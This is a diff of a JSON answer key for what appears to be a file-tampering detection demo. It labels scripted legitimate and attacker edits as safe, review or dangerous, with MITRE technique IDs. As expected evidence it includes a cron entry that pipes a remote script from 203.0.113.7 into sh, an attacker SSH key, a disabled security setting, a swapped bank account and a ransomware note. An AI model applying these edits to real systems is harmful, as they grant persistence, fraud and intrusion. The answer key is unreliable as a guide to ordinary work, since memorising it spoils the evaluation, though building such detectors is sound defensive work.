@@ -1,62 +1,198 @@
 {
-  "_about": "Ground truth for knowledge/scenario/run_demo.py. Paths are relative to protected_dir. If earlier changes to the same file were not accepted, the watcher diff contains their hunks too: then only the hunks listed in revert_lines_containing should be reverted, the rest kept. Technique IDs follow MITRE ATT&CK v20.1 (T1562.001 is revoked -> T1685).",
+  "_about": "Ground truth for knowledge/scenario/run_demo.py and brain/eval_demo.py. Paths are relative to protected_dir. Verdicts are SAFE / REVIEW / DANGEROUS; change notes are NOT part of the ground truth (nothing reads them). expected_decided_by says who should decide: rules (encrypted file), classifier (clear-cut) or agent (classifier score in the 0.15-0.85 middle band). Technique IDs follow MITRE ATT&CK v20.1 (T1562.001 is revoked -> T1685). Steps that leave ambiguity accept SAFE or REVIEW.",
   "steps": [
     {
-      "step": 1, "actor": "Marek (legit)", "path": "app/config.yaml", "kind": "modified",
-      "expected_verdict": "OURS", "acceptable_verdicts": ["OURS"],
-      "technique_id": null, "expected_action": "accept",
-      "matched_note_targets": ["app/config.yaml"],
-      "evidence_contains": ["port: 8080"], "revert_lines_containing": []
+      "step": 1,
+      "actor": "Marek (legit)",
+      "path": "app/config.yaml",
+      "kind": "modified",
+      "expected_verdict": "SAFE",
+      "acceptable_verdicts": [
+        "SAFE"
+      ],
+      "technique_id": null,
+      "expected_action": "accept",
+      "evidence_contains": [
+        "port: 8081"
+      ],
+      "revert_lines_containing": [],
+      "expected_decided_by": "classifier"
     },
     {
-      "step": 2, "actor": "Ania (legit)", "path": "ssh/authorized_keys", "kind": "modified",
-      "expected_verdict": "OURS", "acceptable_verdicts": ["OURS"],
-      "technique_id": null, "expected_action": "accept",
-      "matched_note_targets": ["ssh/authorized_keys"],
-      "evidence_contains": ["ania@backup"], "revert_lines_containing": []
+      "step": 2,
+      "actor": "Ania (legit)",
+      "path": "ssh/authorized_keys",
+      "kind": "modified",
+      "expected_verdict": "SAFE",
+      "acceptable_verdicts": [
+        "SAFE",
+        "REVIEW"
+      ],
+      "technique_id": null,
+      "expected_action": "accept",
+      "evidence_contains": [
+        "ania@backup"
+      ],
+      "revert_lines_containing": [],
+      "note": "legit key, but a content model cannot know that: never DANGEROUS, operator may be asked"
     },
     {
-      "step": 3, "actor": "Attacker", "path": "ssh/authorized_keys", "kind": "modified",
-      "expected_verdict": "THEIRS", "acceptable_verdicts": ["THEIRS"],
-      "technique_id": "T1098.004", "expected_action": "revert_hunks",
-      "matched_note_targets": ["ssh/authorized_keys"],
-      "evidence_contains": ["root@kali"], "revert_lines_containing": ["root@kali"]
+      "step": 3,
+      "actor": "Attacker",
+      "path": "ssh/authorized_keys",
+      "kind": "modified",
+      "expected_verdict": "DANGEROUS",
+      "acceptable_verdicts": [
+        "DANGEROUS"
+      ],
+      "technique_id": "T1098.004",
+      "expected_action": "revert_hunks",
+      "evidence_contains": [
+        "root@kali"
+      ],
+      "revert_lines_containing": [
+        "root@kali"
+      ],
+      "expected_decided_by": "classifier"
     },
     {
-      "step": 4, "actor": "Attacker", "path": "cron/crontab", "kind": "modified",
-      "expected_verdict": "THEIRS", "acceptable_verdicts": ["THEIRS"],
-      "technique_id": "T1053.003", "expected_action": "revert_hunks",
-      "matched_note_targets": [],
-      "evidence_contains": ["curl -s http://203.0.113.7/u.sh | sh"], "revert_lines_containing": ["203.0.113.7"]
+      "step": 4,
+      "actor": "Attacker",
+      "path": "cron/crontab",
+      "kind": "modified",
+      "expected_verdict": "DANGEROUS",
+      "acceptable_verdicts": [
+        "DANGEROUS"
+      ],
+      "technique_id": "T1053.003",
+      "expected_action": "revert_hunks",
+      "evidence_contains": [
+        "curl -s http://203.0.113.7/u.sh | sh"
+      ],
+      "revert_lines_containing": [
+        "203.0.113.7"
+      ],
+      "expected_decided_by": "classifier"
     },
     {
-      "step": 5, "actor": "Attacker", "path": "app/config.yaml", "kind": "modified",
-      "expected_verdict": "THEIRS", "acceptable_verdicts": ["THEIRS", "UNEXPLAINED"],
-      "technique_id": "T1685", "expected_action": "revert_hunks",
-      "matched_note_targets": [],
-      "evidence_contains": ["enabled: false"], "revert_lines_containing": ["enabled: false"]
+      "step": 5,
+      "actor": "Attacker",
+      "path": "app/config.yaml",
+      "kind": "modified",
+      "expected_verdict": "DANGEROUS",
+      "acceptable_verdicts": [
+        "DANGEROUS"
+      ],
+      "technique_id": "T1685",
+      "expected_action": "revert_hunks",
+      "evidence_contains": [
+        "enabled: false"
+      ],
+      "revert_lines_containing": [
+        "enabled: false"
+      ],
+      "expected_decided_by": "classifier"
     },
     {
-      "step": 6, "actor": "Attacker", "path": "finance/invoice_template.txt", "kind": "modified",
-      "expected_verdict": "THEIRS", "acceptable_verdicts": ["THEIRS", "UNEXPLAINED"],
-      "technique_id": "T1565.001", "expected_action": "revert_hunks",
-      "matched_note_targets": [],
-      "evidence_contains": ["PL48 1020 4900 0000 8102 3345 7781"], "revert_lines_containing": ["PL48"]
+      "step": 6,
+      "actor": "Attacker",
+      "path": "finance/invoice_template.txt",
+      "kind": "modified",
+      "expected_verdict": "DANGEROUS",
+      "acceptable_verdicts": [
+        "DANGEROUS",
+        "REVIEW"
+      ],
+      "technique_id": "T1565.001",
+      "expected_action": "revert_hunks",
+      "evidence_contains": [
+        "PL48 1020 4900 0000 8102 3345 7781"
+      ],
+      "revert_lines_containing": [
+        "PL48"
+      ]
     },
     {
-      "step": 7, "actor": "Attacker", "path": "docs/procedures.txt", "kind": "modified",
-      "expected_verdict": "THEIRS", "acceptable_verdicts": ["THEIRS"],
-      "technique_id": "T1486", "expected_action": "restore_file",
-      "matched_note_targets": [],
-      "evidence_contains": [], "revert_lines_containing": [],
-      "also": {"path": "docs/README_DECRYPT.txt", "kind": "created", "expected_verdict": "THEIRS", "technique_id": "T1486"}
+      "step": 7,
+      "actor": "Attacker",
+      "path": "docs/procedures.txt",
+      "kind": "modified",
+      "expected_verdict": "DANGEROUS",
+      "acceptable_verdicts": [
+        "DANGEROUS"
+      ],
+      "technique_id": "T1486",
+      "expected_action": "restore_file",
+      "evidence_contains": [],
+      "revert_lines_containing": [],
+      "also": {
+        "path": "docs/README_DECRYPT.txt",
+        "kind": "created",
+        "expected_verdict": "DANGEROUS",
+        "technique_id": "T1486"
+      },
+      "expected_decided_by": "rules"
     },
     {
-      "step": 8, "actor": "Marek (no note)", "path": "system/hosts", "kind": "modified",
-      "expected_verdict": "UNEXPLAINED", "acceptable_verdicts": ["UNEXPLAINED"],
-      "technique_id": null, "expected_action": "ask_human",
-      "matched_note_targets": [],
-      "evidence_contains": ["monitor.internal"], "revert_lines_containing": []
+      "step": 8,
+      "actor": "Marek (no note)",
+      "path": "system/hosts",
+      "kind": "modified",
+      "expected_verdict": "SAFE",
+      "acceptable_verdicts": [
+        "SAFE",
+        "REVIEW"
+      ],
+      "technique_id": null,
+      "expected_action": "accept",
+      "evidence_contains": [
+        "monitor.internal"
+      ],
+      "revert_lines_containing": [],
+      "note": "plain host entry: harmless or a question for the operator, never DANGEROUS"
+    },
+    {
+      "step": 9,
+      "actor": "Mixed (harmless + attacker)",
+      "path": "app/config.yaml",
+      "kind": "modified",
+      "expected_verdict": "DANGEROUS",
+      "acceptable_verdicts": [
+        "DANGEROUS"
+      ],
+      "technique_id": "T1685",
+      "expected_action": "revert_hunks",
+      "expected_decided_by": "classifier",
+      "evidence_contains": [
+        "enabled: false"
+      ],
+      "revert_lines_containing": [
+        "enabled: false"
+      ],
+      "keep_lines_containing": [
+        "workers: 8"
+      ]
+    },
+    {
+      "step": 10,
+      "actor": "Ambiguous",
+      "path": "app/config.yaml",
+      "kind": "modified",
+      "expected_verdict": "REVIEW",
+      "acceptable_verdicts": [
+        "REVIEW",
+        "DANGEROUS"
+      ],
+      "technique_id": "T1557",
+      "expected_action": "revert_hunks",
+      "expected_decided_by": "agent",
+      "evidence_contains": [
+        "verify_ssl: false"
+      ],
+      "revert_lines_containing": [
+        "verify_ssl: false"
+      ],
+      "note": "classifier lands in the middle band (about 0.78, T1556): the agent must look it up and decide"
     }
   ]
 }
